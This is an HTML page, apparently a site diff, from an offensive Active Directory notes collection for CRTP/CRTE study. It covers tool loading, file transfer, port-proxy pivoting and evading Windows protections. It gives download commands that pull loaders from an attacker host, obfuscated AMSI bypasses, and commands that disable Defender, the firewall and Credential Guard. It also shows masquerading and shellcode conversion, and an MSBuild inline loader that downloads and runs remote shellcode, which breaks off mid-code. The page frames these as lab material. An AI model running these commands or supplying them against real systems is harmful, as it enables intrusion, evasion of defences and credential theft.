@@ -1,0 +1,382 @@
+<!DOCTYPE html>
+<html lang="en" dir="ltr">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Operational Tips | AD notes</title>
+<meta name="description" content="Loading and moving tools, pivoting and dealing with protections. Useful at every stage.">
+<link rel="alternate" hreflang="ar" href="../AD-Operational-Tips.html">
+<meta property="og:type" content="website">
+<meta property="og:title" content="Operational Tips | AD notes">
+<meta property="og:description" content="Loading and moving tools, pivoting and dealing with protections. Useful at every stage.">
+<meta property="og:url" content="https://f0xk3y.github.io/AD-Notes/en/AD-Operational-Tips.html">
+<meta property="og:image" content="https://f0xk3y.github.io/AD-Notes/docs/share.png">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="icon" href="../assets/icon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="../assets/site.css">
+<script>try{var t=localStorage.getItem('theme');if(t)document.documentElement.dataset.theme=t}catch(e){}</script>
+</head>
+<body class="note" data-base="../" data-ui="{&quot;lang&quot;:&quot;en&quot;,&quot;copied&quot;:&quot;Copied&quot;,&quot;copyFail&quot;:&quot;Copy by hand&quot;,&quot;none&quot;:&quot;No results for “{q}”. Try a shorter word or the technique’s name.&quot;,&quot;other&quot;:&quot;Search the Arabic version&quot;,&quot;count&quot;:&quot;{n} results&quot;,&quot;first&quot;:&quot;First {m} of {n} results&quot;,&quot;fail&quot;:&quot;The search file did not load. Check that the assets folder is next to the pages.&quot;}">
+<svg class="sprite" aria-hidden="true"><symbol id="i-git" viewBox="0 0 16 16"><path fill="currentColor" d="M8 0a8 8 0 0 0-2.53 15.59c.4.07.55-.17.55-.38l-.01-1.49c-2.01.37-2.53-.49-2.69-.94-.09-.23-.48-.94-.82-1.13-.28-.15-.68-.52-.01-.53.63-.01 1.08.58 1.23.82.72 1.21 1.87.87 2.33.66.07-.52.28-.87.51-1.07-1.78-.2-3.64-.89-3.64-3.95 0-.87.31-1.59.82-2.15-.08-.2-.36-1.02.08-2.12 0 0 .67-.21 2.2.82a7.6 7.6 0 0 1 4 0c1.53-1.04 2.2-.82 2.2-.82.44 1.1.16 1.92.08 2.12.51.56.82 1.27.82 2.15 0 3.07-1.87 3.75-3.65 3.95.29.25.54.73.54 1.48l-.01 2.2c0 .21.15.46.55.38A8 8 0 0 0 8 0Z"/></symbol>
+<symbol id="i-search" viewBox="0 0 20 20"><path fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" d="M13.5 13.5 18 18M8.5 15a6.5 6.5 0 1 0 0-13 6.5 6.5 0 0 0 0 13Z"/></symbol>
+<symbol id="i-menu" viewBox="0 0 20 20"><path fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" d="M2 5h16M2 10h16M2 15h16"/></symbol>
+<symbol id="i-theme" viewBox="0 0 20 20"><circle cx="10" cy="10" r="7" fill="none" stroke="currentColor" stroke-width="2"/><path fill="currentColor" d="M10 3a7 7 0 0 1 0 14Z"/></symbol></svg>
+<a class="skip" href="#main">Skip to content</a>
+<header class="bar">
+<button type="button" class="ib menu" aria-expanded="false" aria-controls="nav"><svg aria-hidden="true"><use href="#i-menu"/></svg><span>Contents</span></button>
+<a class="brand" href="index.html">AD notes</a>
+<button type="button" class="ib find" aria-haspopup="dialog"><svg aria-hidden="true"><use href="#i-search"/></svg><span>Search the notes</span><kbd>/</kbd></button>
+<button type="button" class="ib theme" aria-label="Switch between light and dark" title="Switch between light and dark"><svg aria-hidden="true"><use href="#i-theme"/></svg></button>
+<a class="lang" href="../AD-Operational-Tips.html" lang="ar" hreflang="ar">العربية</a>
+</header>
+<div class="layout">
+<nav id="nav" aria-label="Notes and sections"><ol class="path"><li class="band b1"><span class="held">You have a normal user</span><ol><li><a class="stop" href="AD-Enumeration-Cheatsheet.html" dir="ltr">Enumeration</a></li><li><a class="stop" href="Windows-Local-PrivEsc.html" dir="ltr">Windows Local PrivEsc</a></li><li><a class="stop" href="AD-Privilege-Escalation.html" dir="ltr">AD Privilege Escalation</a></li></ol></li><li class="band b2"><span class="held">You are admin on a machine</span><ol><li><a class="stop" href="AD-Lateral-Movement.html" dir="ltr">Lateral Movement</a></li><li><a class="stop" href="AD-Credential-Dumping.html" dir="ltr">Credential Dumping</a></li><li><a class="stop" href="AD-Kerberos-Delegation.html" dir="ltr">Kerberos Delegation</a></li></ol></li><li class="band b3"><span class="held">You are Domain Admin</span><ol><li><a class="stop" href="AD-Domain-Persistence.html" dir="ltr">Domain Persistence</a></li><li><a class="stop" href="AD-Trusts-Cross-Forest.html" dir="ltr">Trusts and Cross-Forest</a></li></ol></li><li class="band b0"><span class="held">At any stage</span><ol><li class="cur"><a class="stop" href="AD-Operational-Tips.html" aria-current="page" dir="ltr">Operational Tips</a><ol class="toc"><li><a href="#AD-Operational-Tips-s2">OPSEC key</a></li><li><a href="#AD-Operational-Tips-s3">1. Loading tools</a></li><li><a href="#AD-Operational-Tips-s4">2. Tool Transfer</a></li><li><a href="#AD-Operational-Tips-s5">3. Pivoting through the firewall (portproxy)</a></li><li><a href="#AD-Operational-Tips-s6">4. Session Cosmetics</a></li><li><a href="#AD-Operational-Tips-s7">5. Conversions &amp; Encoding</a></li><li><a href="#AD-Operational-Tips-s8">6. Dealing with protections (AMSI / AV / WDAC / Credential Guard / EDR)</a><ol><li><a href="#AD-Operational-Tips-s9">6.1 AMSI Bypass</a></li><li><a href="#AD-Operational-Tips-s10">6.2 Disabling Defender / Firewall</a></li><li><a href="#AD-Operational-Tips-s11">6.3 Credential Guard</a></li><li><a href="#AD-Operational-Tips-s12">6.4 WDAC (Windows Defender Application Control)</a></li><li><a href="#AD-Operational-Tips-s13">6.5 Checking for EDR</a></li><li><a href="#AD-Operational-Tips-s14">6.6 Masquerading and Shellcode</a></li><li><a href="#AD-Operational-Tips-s15">6.7 Getting past AppLocker / Application Whitelisting</a></li></ol></li><li><a href="#AD-Operational-Tips-s17">7. Collecting credentials quickly</a></li><li><a href="#AD-Operational-Tips-s18">8. Privileges and accounts</a></li><li><a href="#AD-Operational-Tips-s19">9. PowerShell Remoting to an IP (TrustedHosts)</a></li><li><a href="#AD-Operational-Tips-s20">10. Finding JEA files / tickets / tools</a></li><li><a href="#AD-Operational-Tips-s21">Bypass tooling and references</a></li></ol></li></ol></li></ol></nav>
+<main id="main" tabindex="-1"><article class="prose">
+<h1 id="AD-Operational-Tips-s1">Active Directory – Operational Tips &amp; Toolkit</h1>
+<p class="need b0"><span>Where you start:</span> At any stage</p>
+
+<blockquote>
+<p class="k k-intro">Notes on the practical things you use all the time in CRTP / CRTE: loading tools with OPSEC in mind, moving them between machines, pivoting through the firewall, conversions (hash / ccache / base64), dealing with protections (AMSI / Defender / WDAC / Credential Guard / EDR), and quick credential collection.</p>
+<p class="k k-warn"><strong>Warning:</strong> the commands that disable protections (Defender / Credential Guard / Firewall) and the AMSI bypass <strong>are written to the event log and weaken the machine</strong>. Use them only in the lab or an authorized test, and understand that they are <strong>loud</strong> (<span class="sig high" role="img" aria-label="Loud"></span>). Replace placeholders such as <code>&lt;AES256 key&gt;</code>, <code>&lt;password&gt;</code> and <code>&lt;attacker IP&gt;</code> with your own values.</p>
+</blockquote>
+<h3 id="AD-Operational-Tips-s2">OPSEC key <a class="anchor" href="#AD-Operational-Tips-s2" aria-label="Link to this section">#</a></h3>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>Symbol</th>
+<th>Meaning</th>
+</tr>
+</thead><tbody><tr>
+<td><span class="sig low" role="img" aria-label="Quiet"></span></td>
+<td>Quiet: hard to detect</td>
+</tr>
+<tr>
+<td><span class="sig med" role="img" aria-label="Medium"></span></td>
+<td>Medium: may get logged</td>
+</tr>
+<tr>
+<td><span class="sig high" role="img" aria-label="Loud"></span></td>
+<td>Loud: easily detected (MDI / SIEM / EDR)</td>
+</tr>
+</tbody></table></div>
+<h2 id="AD-Operational-Tips-s3"><span class="num">1.</span> Loading tools <a class="anchor" href="#AD-Operational-Tips-s3" aria-label="Link to this section">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/OmerYa/Invisi-Shell"><svg aria-hidden="true"><use href="#i-git"/></svg>OmerYa/Invisi-Shell</a>
+<a class="tool" dir="ltr" href="https://github.com/PowerShellMafia/PowerSploit"><svg aria-hidden="true"><use href="#i-git"/></svg>PowerShellMafia/PowerSploit</a></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">InviShell (Invisi-Shell) – disables ScriptBlock/Module logging and AMSI for this session only</bdi></span>
+C:\AD\Tools\InviShell\RunWithRegistryNonAdmin.bat       <span class="c"> # <bdi dir="ltr">without admin</bdi></span>
+C:\AD\Tools\InviShell\RunWithPathAsAdmin.bat            <span class="c"> # <bdi dir="ltr">with admin</bdi></span>
+
+<span class="c"># <bdi dir="ltr">AD Module (no installation needed – just a DLL)</bdi></span>
+Import-Module C:\AD\Tools\ADModule\ActiveDirectory\ActiveDirectory.psd1
+
+<span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+. C:\AD\Tools\PowerView.ps1</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> Open <strong>InviShell first</strong>, then load PowerView inside it → logging is disabled for the session. Use a <strong>separate session</strong> for the AD Module, apart from PowerView, to stay quieter.</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">copy InviShell to another machine (the DLL + the bat)</bdi></span>
+echo F | xcopy C:\AD\Tools\InviShell\InShellProf.dll \\SYS-DC.techsys.corp\C$\Users\Public\Downloads\InShellProf.dll /Y
+echo F | xcopy C:\AD\Tools\InviShell\RunWithPathAsAdmin.bat \\SYS-DC.techsys.corp\C$\Users\Public\Downloads\RunWithPathAsAdmin.bat /Y</code></pre></div>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span> InviShell is the quietest way to run PowerShell tooling. Copying files over <code>C$</code> = <span class="sig med" role="img" aria-label="Medium"></span> (Event 5145).</p>
+<h2 id="AD-Operational-Tips-s4"><span class="num">2.</span> Tool Transfer <a class="anchor" href="#AD-Operational-Tips-s4" aria-label="Link to this section">#</a></h2>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">from your current machine to another (SMB)</bdi></span>
+echo F | xcopy C:\AD\Tools\Loader.exe \\SYS-DC\C$\Users\Public\Loader.exe /Y
+
+<span class="c"># <bdi dir="ltr">with local credentials to another machine (mount → copy → unmount)</bdi></span>
+net use x: \\us-mailmgmt\C$\Users\Public /user:us-mailmgmt\Administrator &lt;password&gt;
+echo F | xcopy C:\AD\Tools\Loader.exe x:\Loader.exe
+net use x: /d
+
+<span class="c"># <bdi dir="ltr">from your own web server (HTTP)</bdi></span>
+bitsadmin /transfer job /priority normal http://&lt;attacker IP&gt;:8080/Loader.exe C:\Users\Public\Loader.exe
+certutil -urlcache -f http://&lt;attacker IP&gt;:8080/Loader.exe C:\Users\Public\Loader.exe</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> <code>bitsadmin</code> uses the BITS service (slightly quieter), while <code>certutil -urlcache</code> is well known and easily detected. <code>net use</code> with local creds helps when there is no trust or you want to use a local admin account on a specific machine.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig high" role="img" aria-label="Loud"></span> <code>certutil</code> is among the most watched. <span class="sig med" role="img" aria-label="Medium"></span> <code>bitsadmin</code>. Prefer an internal SMB copy.</p>
+<h2 id="AD-Operational-Tips-s5"><span class="num">3.</span> Pivoting through the firewall (portproxy) <a class="anchor" href="#AD-Operational-Tips-s5" aria-label="Link to this section">#</a></h2>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">open a local port that leads to a service inside the network (listen 8080 → forward to target:80)</bdi></span>
+netsh interface portproxy add v4tov4 listenport=8080 listenaddress=0.0.0.0 connectport=80 connectaddress=&lt;internal target IP&gt;
+
+<span class="c"># <bdi dir="ltr">list all port proxies</bdi></span>
+netsh interface portproxy show all
+
+<span class="c"># <bdi dir="ltr">delete it when you are done</bdi></span>
+netsh interface portproxy delete v4tov4 listenport=8080 listenaddress=0.0.0.0</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> It turns the machine you are on into a <strong>relay</strong>: anyone who talks to its <code>listenport</code> is connected to <code>connectaddress:connectport</code>. Useful for going through a reachable machine to an internal service you cannot reach, or for letting tooling on a machine talk to your web server through <code>127.0.0.1</code>.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig med" role="img" aria-label="Medium"></span> It changes network settings on the machine and needs admin. Delete the rule when you are done.</p>
+<h2 id="AD-Operational-Tips-s6"><span class="num">4.</span> Session Cosmetics <a class="anchor" href="#AD-Operational-Tips-s6" aria-label="Link to this section">#</a></h2>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">change the PowerShell window title</bdi></span>
+$host.ui.RawUI.WindowTitle = &quot;NAME&quot;
+$host.ui.RawUI.WindowTitle = &quot;$env:computername $env:username&quot;  <span class="c"> # <bdi dir="ltr">handy for knowing where you are</bdi></span>
+
+<span class="c"># <bdi dir="ltr">change the cmd window title</bdi></span>
+title NAME</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> Not an attack technique, but it keeps you from mixing up several open sessions for different machines/users.</p>
+<h2 id="AD-Operational-Tips-s7"><span class="num">5.</span> Conversions &amp; Encoding <a class="anchor" href="#AD-Operational-Tips-s7" aria-label="Link to this section">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/GhostPack/Rubeus"><svg aria-hidden="true"><use href="#i-git"/></svg>GhostPack/Rubeus</a>
+<a class="tool" dir="ltr" href="https://github.com/gentilkiwi/kekeo"><svg aria-hidden="true"><use href="#i-git"/></svg>gentilkiwi/kekeo</a>
+<a class="tool" dir="ltr" href="https://github.com/skelsec/minikerberos"><svg aria-hidden="true"><use href="#i-git"/></svg>skelsec/minikerberos</a></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">password → hash (NTLM / AES) with Rubeus</bdi></span>
+Rubeus.exe hash /password:&lt;password&gt; /user:&lt;DOMAIN\USER&gt; /domain:&lt;FULL.DOMAIN&gt;
+
+<span class="c"># <bdi dir="ltr">load a user's credentials into a variable (for -Credential)</bdi></span>
+$SecPassword = ConvertTo-SecureString '&lt;password&gt;' -AsPlainText -Force
+$Cred = New-Object System.Management.Automation.PSCredential('essos\missandei', $SecPassword)
+
+<span class="c"># <bdi dir="ltr">ccache (Linux/impacket) → kirbi (Windows/Rubeus)</bdi></span>
+kekeo.exe &quot;misc::convert kirbi C:\path\ticket.ccache&quot; &quot;exit&quot;
+Minikerberos-ccache2kirbi.exe &lt;user&gt;@&lt;DOMAIN&gt;.ccache .
+
+<span class="c"># <bdi dir="ltr">encode a file's contents as Base64 (Unicode – ready for -EncodedCommand or a download cradle)</bdi></span>
+[Convert]::ToBase64String([System.Text.Encoding]::Unicode.GetBytes((Get-Content &quot;C:\AD\Tools\script.ps1&quot; -Raw)))
+
+<span class="c"># <bdi dir="ltr">convert a file to ASCII (fixes encoding problems in server lists)</bdi></span>
+Get-Content InputFile | Set-Content -Encoding ascii OutputFile
+
+<span class="c"># <bdi dir="ltr">unzip from the command line (without tools)</bdi></span>
+tar -xf file.zip</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> <code>Rubeus hash</code> gives you the NTLM, AES128 and AES256 from the password so you can do OPtH with AES (quieter than RC4). Converting ccache ↔ kirbi helps when switching between Linux tools (impacket / certipy) and Windows tools (Rubeus / Mimikatz).</p>
+<h2 id="AD-Operational-Tips-s8"><span class="num">6.</span> Dealing with protections (AMSI / AV / WDAC / Credential Guard / EDR) <a class="anchor" href="#AD-Operational-Tips-s8" aria-label="Link to this section">#</a></h2>
+<blockquote>
+<p><span class="sig high" role="img" aria-label="Loud"></span> <strong>This whole section is loud.</strong> Commands that disable a protection are plainly visible to defenders. They are here for knowledge and the lab environment.</p>
+</blockquote>
+<h3 id="AD-Operational-Tips-s9">6.1 AMSI Bypass <a class="anchor" href="#AD-Operational-Tips-s9" aria-label="Link to this section">#</a></h3>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/senzee1984/Amsi_Bypass_In_2023"><svg aria-hidden="true"><use href="#i-git"/></svg>senzee1984/Amsi_Bypass_In_2023</a></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">(a) obfuscated – sets amsiInitFailed = true</bdi></span>
+S`eT-It`em ( 'V'+'aR' + 'IA' + ('blE:1'+'q2') + ('uZ'+'x') ) ( [TYpE]( &quot;{1}{0}&quot;-F'F','rE' ) ) ; ( Get-varI`A`BLE ( ('1Q'+'2U') +'zX' ) -VaL ).&quot;A`ss`Embly&quot;.&quot;GET`TY`Pe&quot;(( &quot;{6}{3}{1}{4}{2}{0}{5}&quot; -f('Uti'+'l'),'A',('Am'+'si'),('.Man'+'age'+'men'+'t.'),('u'+'to'+'mation.'),'s',('Syst'+'em') ) ).&quot;g`etf`iElD&quot;( ( &quot;{0}{2}{1}&quot; -f('a'+'msi'),'d',('I'+'nitF'+'aile') ),( &quot;{2}{4}{0}{1}{3}&quot; -f ('S'+'tat'),'i',('Non'+'Publ'+'i'),'c','c,' )).&quot;sE`T`VaLUE&quot;( ${n`ULl},${t`RuE} )
+
+<span class="c"># <bdi dir="ltr">(b) Base64 – looks for AmsiUtils / amsiInitFailed in encoded form</bdi></span>
+[Ref].Assembly.GetType('System'+'.Management.Automation.'+$([Text.Encoding]::Unicode.GetString([Convert]::FromBase64String('QQBtAHMAaQBVAHQAaQBsAHMA')))).GetField($([Text.Encoding]::Unicode.GetString([Convert]::FromBase64String('YQBtAHMAaQBJAG4AaQB0AEYAYQBpAGwAZQBkAA=='))),'NonPublic,Static').SetValue($null,$true)
+
+<span class="c"># <bdi dir="ltr">(c) Memory patch – overwrites amsiContext (looks for *iUtils / *Context)</bdi></span>
+$a=[Ref].Assembly.GetTypes();Foreach($b in $a){if($b.Name -like &quot;*iUtils&quot;){$c=$b}};$d=$c.GetFields('NonPublic,Static');Foreach($e in $d){if($e.Name -like &quot;*Context&quot;){$f=$e}};$g=$f.GetValue($null);[IntPtr]$ptr=$g;[Int32[]]$buf=@(0);[System.Runtime.InteropServices.Marshal]::Copy($buf,0,$ptr,1)
+
+<span class="c"># <bdi dir="ltr">AMSI bypass inside a remote session (Invoke-Command)</bdi></span>
+Invoke-Command -Scriptblock {&lt;AMSI bypass from above&gt;} -Session $sess</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> All of these stop AMSI from scanning what comes next in the <strong>same process</strong>. (a) and (b) set <code>amsiInitFailed</code>, and (c) patches memory. Microsoft keeps updating its signatures, so any of them may be detected → try another one or use InviShell instead.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig high" role="img" aria-label="Loud"></span> Known signatures; some are caught before they even run. InviShell is quieter.</p>
+<h3 id="AD-Operational-Tips-s10">6.2 Disabling Defender / Firewall <a class="anchor" href="#AD-Operational-Tips-s10" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>Set-MpPreference -DisableRealtimeMonitoring $true
+Set-MpPreference -DisableIOAVProtection $true
+Set-MpPreference -DisableBehaviorMonitoring $true
+netsh advfirewall set allprofiles state off
+Set-ExecutionPolicy Unrestricted -Force
+reg add &quot;HKLM\SOFTWARE\Policies\Microsoft\Windows Defender&quot; /v DisableAntiSpyware /t REG_DWORD /d 1 /f</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> These turn off real-time protection and the firewall. They need admin, and <strong>Tamper Protection</strong> (if enabled) blocks <code>Set-MpPreference</code>. <code>Set-ExecutionPolicy</code> is not a real protection (easy to get around), but changing it makes running scripts easier.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig high" role="img" aria-label="Loud"></span> Event 5001 (Defender turned off), and firewall changes are logged. MDE detects tampering.</p>
+<h3 id="AD-Operational-Tips-s11">6.3 Credential Guard <a class="anchor" href="#AD-Operational-Tips-s11" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">1) running?  (SecurityServicesRunning contains 1 = Credential Guard)</bdi></span>
+(Get-CimInstance -ClassName Win32_DeviceGuard -Namespace root\Microsoft\Windows\DeviceGuard).SecurityServicesRunning
+<span class="c"># <bdi dir="ltr">{1} = running   |   {0} = off</bdi></span>
+
+<span class="c"># <bdi dir="ltr">2) locked with a UEFI lock?  (LsaCfgFlags = 2 means running without a UEFI lock → it can be turned off)</bdi></span>
+reg query HKLM\SYSTEM\CurrentControlSet\Control\Lsa /v LsaCfgFlags
+
+<span class="c"># <bdi dir="ltr">3) turn it off (needs a reboot)</bdi></span>
+reg add &quot;HKLM\SYSTEM\CurrentControlSet\Control\Lsa&quot; /v LsaCfgFlags /t REG_DWORD /d 0 /f
+reg add &quot;HKLM\SOFTWARE\Policies\Microsoft\Windows\DeviceGuard&quot; /v LsaCfgFlags /t REG_DWORD /d 0 /f
+shutdown /r /t 0</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> Credential Guard isolates the LSASS secrets in VBS, so <code>sekurlsa::logonpasswords</code> does not work. If <code>LsaCfgFlags = 2</code> (no UEFI lock), you can turn it off through the registry + a reboot, and after the reboot credentials will be in memory again. With a UEFI lock, the registry alone is not enough. <strong>Even with Credential Guard</strong> you can take <strong>service tickets</strong> (<code>sekurlsa::ekeys</code> / Kerberos): see the Lateral Movement section.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig high" role="img" aria-label="Loud"></span> Rebooting a DC/server is extremely noticeable.</p>
+<h3 id="AD-Operational-Tips-s12">6.4 WDAC (Windows Defender Application Control) <a class="anchor" href="#AD-Operational-Tips-s12" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">1) enabled?  (UsermodeCodeIntegrityPolicyEnforcementStatus: 2 = enforced, 0 = off)</bdi></span>
+(Get-CimInstance -ClassName Win32_DeviceGuard -Namespace root\Microsoft\Windows\DeviceGuard).UsermodeCodeIntegrityPolicyEnforcementStatus
+
+<span class="c"># <bdi dir="ltr">2) policies are stored here</bdi></span>
+<span class="c">#    <bdi dir="ltr">C:\Windows\System32\CodeIntegrity</bdi></span>
+<span class="c">#    <bdi dir="ltr">C:\Windows\System32\CodeIntegrity\CiPolicies\Active</bdi></span>
+
+<span class="c"># <bdi dir="ltr">3) convert the .bin to XML to read the rules and look for &quot;Allow&quot; (CIPolicyParser.ps1)</bdi></span>
+ConvertFrom-CIPolicy -BinaryFilePath DG.bin.p7 -XmlFilePath policy.xml</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> WDAC decides which executables/scripts are allowed to run. If you read the policy and find <strong>Allowed</strong> paths or publishers, you can run your tools from those paths or signed by those publishers (LOLBAS, or folders such as <code>C:\Windows\Tasks</code>). Enforcement (2) versus audit (anything else).</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig med" role="img" aria-label="Medium"></span> Reading the policies is quiet enumeration; running what is blocked is what gets noticed.</p>
+<h3 id="AD-Operational-Tips-s13">6.5 Checking for EDR <a class="anchor" href="#AD-Operational-Tips-s13" aria-label="Link to this section">#</a></h3>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/PwnDexter/Invoke-EDRChecker"><svg aria-hidden="true"><use href="#i-git"/></svg>PwnDexter/Invoke-EDRChecker</a></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>Invoke-EDRChecker                                  <span class="c"> # <bdi dir="ltr">the current machine</bdi></span>
+Invoke-EDRChecker -Remote -ComputerName &lt;Computer&gt; <span class="c"> # <bdi dir="ltr">a remote machine</bdi></span></code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> It looks for processes / services / DLLs / drivers known to belong to EDR/AV products, so you know what you are facing <strong>before</strong> running your tools.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span> Local recon, but it reads a lot of things.</p>
+<h3 id="AD-Operational-Tips-s14">6.6 Masquerading and Shellcode <a class="anchor" href="#AD-Operational-Tips-s14" aria-label="Link to this section">#</a></h3>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/electron/rcedit"><svg aria-hidden="true"><use href="#i-git"/></svg>electron/rcedit</a>
+<a class="tool" dir="ltr" href="https://github.com/TheWover/donut"><svg aria-hidden="true"><use href="#i-git"/></svg>TheWover/donut</a></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">change your tool's metadata (ProductName / FileDescription...) so it looks legit</bdi></span>
+rcedit-x64.exe payload.exe --set-version-string &quot;ProductName&quot; &quot;&lt;product name&gt;&quot;
+
+<span class="c"># <bdi dir="ltr">convert an EXE/DLL to shellcode (donut) to inject it in memory without dropping a file</bdi></span>
+donut.exe -f 1 -p &quot;&lt;args&gt;&quot; -i executable.exe -o out.bin
+<span class="c"># <bdi dir="ltr">example: donut.exe -f 1 -p &quot;-sc -f --write nano.dmp&quot; -i nanodump.x64.exe -o nano.bin</bdi></span></code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> <code>rcedit</code> edits a file&#39;s properties so it looks like an ordinary program. <code>donut</code> produces shellcode from an executable for in-memory execution (loaders / injection) without writing the EXE to disk.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig high" role="img" aria-label="Loud"></span> Evasion techniques; modern EDR detects injection and unsigned modules.</p>
+<h3 id="AD-Operational-Tips-s15">6.7 Getting past AppLocker / Application Whitelisting <a class="anchor" href="#AD-Operational-Tips-s15" aria-label="Link to this section">#</a></h3>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/api0cradle/UltimateAppLockerByPassList"><svg aria-hidden="true"><use href="#i-git"/></svg>api0cradle/UltimateAppLockerByPassList</a>
+<a class="tool" dir="ltr" href="https://github.com/o1mate/AppLocker-Bypass"><svg aria-hidden="true"><use href="#i-git"/></svg>o1mate/AppLocker-Bypass</a></p>
+<p class="k k-note"><strong>The idea:</strong> AppLocker (and WDAC) block executables/scripts that are not approved. Getting past them = running the code through a <strong>Microsoft-signed binary (LOLBAS)</strong> that is already allowed, so it is not checked as your own EXE/DLL. The best-known method is <strong>MSBuild</strong>: it compiles and runs C# <strong>inline</strong> from a <code>.csproj</code> file without dropping an EXE on disk (MITRE <strong>T1127.001</strong>).</p>
+<h4 id="AD-Operational-Tips-s16">MSBuild inline task (the exam&#39;s <code>Bypass.csproj</code>) <a class="anchor" href="#AD-Operational-Tips-s16" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>&lt;!-- run it with:  C:\Windows\Microsoft.NET\Framework64\v4.0.30319\MSBuild.exe Bypass.csproj
+     replace PayloadUrl with your own shellcode URL (for example from Metasploit / Cobalt Strike / donut) --&gt;
+&lt;Project ToolsVersion=&quot;4.0&quot; xmlns=&quot;http://schemas.microsoft.com/developer/msbuild/2003&quot;&gt;
+  &lt;Target Name=&quot;MSBuild&quot;&gt;
+    &lt;MSBuildTest/&gt;
+  &lt;/Target&gt;
+
+  &lt;UsingTask TaskName=&quot;MSBuildTest&quot;
+             TaskFactory=&quot;CodeTaskFactory&quot;
+             AssemblyFile=&quot;C:\Windows\Microsoft.Net\Framework64\v4.0.30319\Microsoft.Build.Tasks.v4.0.dll&quot;&gt;
+    &lt;ParameterGroup /&gt;
+    &lt;Task&gt;
+      &lt;Code Type=&quot;Class&quot; Language=&quot;cs&quot;&gt;
+        &lt;![CDATA[
+        using System;
+        using System.Net;
+        using System.Runtime.InteropServices;
+        using Microsoft.Build.Framework;
+        using Microsoft.Build.Utilities;
+
+        public class MSBuildTest : Task, ITask
+        {
+            private const string PayloadUrl = &quot;http://&lt;attacker IP&gt;:80/download/file.bin&quot;;
+
+            public override bool Execute()
+            {
+                try
+                {
+                    Log.LogMessage(MessageImportance.High, &quot;[*] Downloading payload from &quot; + PayloadUrl);
+
+                    byte[] shellcode;
+                    using (var client = new WebClient())
+                    {
+                        shellcode = client.DownloadData(PayloadUrl);
+                    }
+
+                    Log.LogMessage(MessageImportance.High, &quot;[*] Payload size: &quot; + shellcode.Length + &quot; bytes&quot;);
+
+                    IntPtr hKernel = LoadLibrary(&quot;kernel32.dll&quot;);
+                    if (hKernel == IntPtr.Zero) { Log.LogError(&quot;[-] LoadLibrary failed&quot;); return false; }
+
+                    IntPtr pVirtualAlloc  = GetProcAddress(hKernel, &quot;VirtualAlloc&quot;);
+                    IntPtr pCreateThread  = GetProcAddress(hKernel, &quot;CreateThread&quot;);
+                    IntPtr pWaitForSingle = GetProcAddress(hKernel, &quot;WaitForSingleObject&quot;);
+
+                    if (pVirtualAlloc == IntPtr.Zero || pCreateThread == IntPtr.Zero || pWaitForSingle == IntPtr.Zero)
+                    {
+                        Log.LogError(&quot;[-] Failed to resolve API addresses&quot;);
+                        return false;
+                    }
+
